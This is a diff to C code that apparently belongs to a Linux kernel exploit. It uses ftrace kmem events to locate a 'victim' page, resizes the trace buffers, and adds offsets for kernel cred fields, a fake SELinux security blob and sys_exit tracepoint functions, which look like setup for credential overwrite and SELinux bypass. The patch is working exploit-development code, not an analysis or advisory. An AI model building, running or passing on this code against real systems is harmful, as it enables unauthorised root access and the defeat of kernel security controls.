@@ -134,6 +134,10 @@ static void enable_events(void)
         "enable_event:kmem:mm_page_free\n",
         "enable_event:kmem:mm_page_alloc\n",
     };
+    /* Upstream sizes the ring to 16 MB per CPU before enabling: the stock
+     * per-CPU buffer overflows under load and drops kmem records, which
+     * collapses kept[] below the victim index ("victim index missing"). */
+    wr(TR "/buffer_size_kb", "16384\n");
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
         wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
 }
@@ -264,7 +268,7 @@ static int discover_page_types(unsigned char *raw)
     usleep(30000);
     ptimer_trace_stop();
 
-    n = ptimer_read_cpu(ptimer_state()->cpu, raw, 32u << 20);
+    n = ptimer_read_cpu(ptimer_state()->cpu, raw, 20u << 20);
     if (n <= 0)
         return -1;
     for (size_t i = 16; i + 12 <= (size_t)n; i += 4)
@@ -446,7 +450,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
     }
     usleep(3000);
     ptimer_trace_stop();
-    n = ptimer_read_cpu(ptimer_state()->cpu, raw, 32u << 20);
+    n = ptimer_read_cpu(ptimer_state()->cpu, raw, 20u << 20);
     if (n <= 0)
         return 0;
 
@@ -658,6 +662,16 @@ void ptimer_apply_config(const struct ptimer_config *config)
     ptimer_state()->init_ucounts_off = config->init_ucounts_off;
     ptimer_state()->init_groups_off = config->init_groups_off;
     ptimer_state()->fullcap = config->fullcap;
+    ptimer_state()->cred_uid_off = config->cred_uid_off;
+    ptimer_state()->cred_caps_off = config->cred_caps_off;
+    ptimer_state()->cred_security_off = config->cred_security_off;
+    ptimer_state()->cred_user_off = config->cred_user_off;
+    ptimer_state()->cred_user_ns_off = config->cred_user_ns_off;
+    ptimer_state()->cred_ucounts_off = config->cred_ucounts_off;
+    ptimer_state()->cred_groups_off = config->cred_groups_off;
+    ptimer_state()->fake_tsec_off = config->fake_tsec_off;
+    ptimer_state()->selinux_blob_off = config->selinux_blob_off;
+    ptimer_state()->sys_exit_tp_funcs_off = config->sys_exit_tp_funcs_off;
     ptimer_state()->cpu = config->cpu;
 }
 
@@ -685,7 +699,7 @@ int ptimer_setup(const struct ptimer_config *config)
     kick_rss();
     usleep(50000);
     if (!ptimer_state()->raw) {
-        ptimer_state()->raw = malloc(48u << 20);
+        ptimer_state()->raw = malloc(20u << 20);
         if (!ptimer_state()->raw) {
             ptimer_logf("[-] ptimer raw buffer allocation failed\n");
             return -1;
